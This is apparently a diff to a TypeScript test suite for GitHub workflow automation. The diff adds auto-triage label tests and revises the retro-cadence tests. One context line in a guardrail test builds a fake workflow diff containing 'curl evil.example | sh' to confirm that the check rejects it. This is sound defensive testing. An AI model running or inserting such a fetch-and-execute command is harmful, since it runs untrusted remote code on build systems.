@@ -10,6 +10,7 @@ import {
   isRenovateUsesOnlyDiff,
   isTrustedOperator,
   MANAGED_REPOS,
+  needsAutoTriage,
 } from "./workflows/_lib/config.ts";
 import { extractClosingIssueNumbers, scanConflictMarkers } from "./workflows/_lib/github.ts";
 import {
@@ -75,6 +76,21 @@ describe("t3 workflows config & guardrails", () => {
     const sneakRunDiff = `${usesOnlyDiff}\n+        run: curl evil.example | sh`;
     assert.equal(isRenovateUsesOnlyDiff([".github/workflows/ci.yml"], sneakRunDiff), false);
     assert.equal(isRenovateUsesOnlyDiff(["package.json"], usesOnlyDiff), false);
+  });
+
+  it("auto-triages unlabeled and needs-triage issues while skipping wayfinder, Renovate, and triaged roles", () => {
+    assert.equal(needsAutoTriage({ author: "soodoh", labels: ["needs-triage"] }), true);
+    assert.equal(needsAutoTriage({ author: "soodoh", labels: ["bug"] }), true);
+    assert.equal(needsAutoTriage({ author: "soodoh", labels: [] }), true);
+    assert.equal(needsAutoTriage({ author: "soodoh", labels: ["wayfinder:grilling"] }), false);
+    assert.equal(needsAutoTriage({ author: "soodoh", labels: ["wayfinder:map"] }), false);
+    assert.equal(needsAutoTriage({ author: "app/renovate", labels: [] }), false);
+    assert.equal(needsAutoTriage({ author: "soodoh", labels: ["ready-for-agent"] }), false);
+    assert.equal(needsAutoTriage({ author: "soodoh", labels: ["ready-for-human"] }), false);
+    assert.equal(
+      needsAutoTriage({ author: "soodoh", labels: ["needs-triage", "agent-working"] }),
+      false,
+    );
   });
 
   it("scans added diff lines for leftover merge conflict markers and extracts closing issues", () => {
@@ -167,13 +183,24 @@ describe("t3 workflows routing & usage caps", () => {
 });
 
 describe("t3 workflows retro cadence & cooldowns", () => {
-  it("triggers retro at >= 10 notes or >= 7 days with >= 1 note", () => {
+  it("triggers retro at >= 10 implement runs or >= 7 days with >= 1 note", () => {
     const now = Date.parse("2026-12-13T08:41:00Z");
-    assert.equal(isRetroDue(0, "2026-12-01T00:00:00Z", now), false);
-    assert.equal(isRetroDue(10, "2026-12-13T00:00:00Z", now), true);
-    assert.equal(isRetroDue(3, "2026-12-10T00:00:00Z", now), false);
-    assert.equal(isRetroDue(1, "2026-12-05T00:00:00Z", now), true);
-    assert.equal(isRetroDue(1, null, now), true);
+    const makeNotes = (
+      count: number,
+      stage: "triage" | "implement" | "review",
+      createdAt = "2026-12-12T00:00:00Z",
+    ) => Array.from({ length: count }, () => ({ stage, createdAt }));
+
+    assert.equal(isRetroDue([], "2026-12-01T00:00:00Z", now), false);
+    // 10 non-implement notes within 7 days do NOT trigger early retro.
+    assert.equal(isRetroDue(makeNotes(10, "review"), "2026-12-10T00:00:00Z", now), false);
+    // 10 implement runs DO trigger immediately.
+    assert.equal(isRetroDue(makeNotes(10, "implement"), "2026-12-13T00:00:00Z", now), true);
+    // 1 note after >= 7 days since last retro triggers weekly retro.
+    assert.equal(isRetroDue(makeNotes(1, "review"), "2026-12-05T00:00:00Z", now), true);
+    // Fresh repo with no watermark waits 7 days from oldest note (doesn't fire on first run).
+    assert.equal(isRetroDue(makeNotes(1, "implement", "2026-12-12T00:00:00Z"), null, now), false);
+    assert.equal(isRetroDue(makeNotes(1, "implement", "2026-12-05T00:00:00Z"), null, now), true);
   });
 
   it("enforces 30-day dismissal cooldown and normalizes fingerprints", () => {
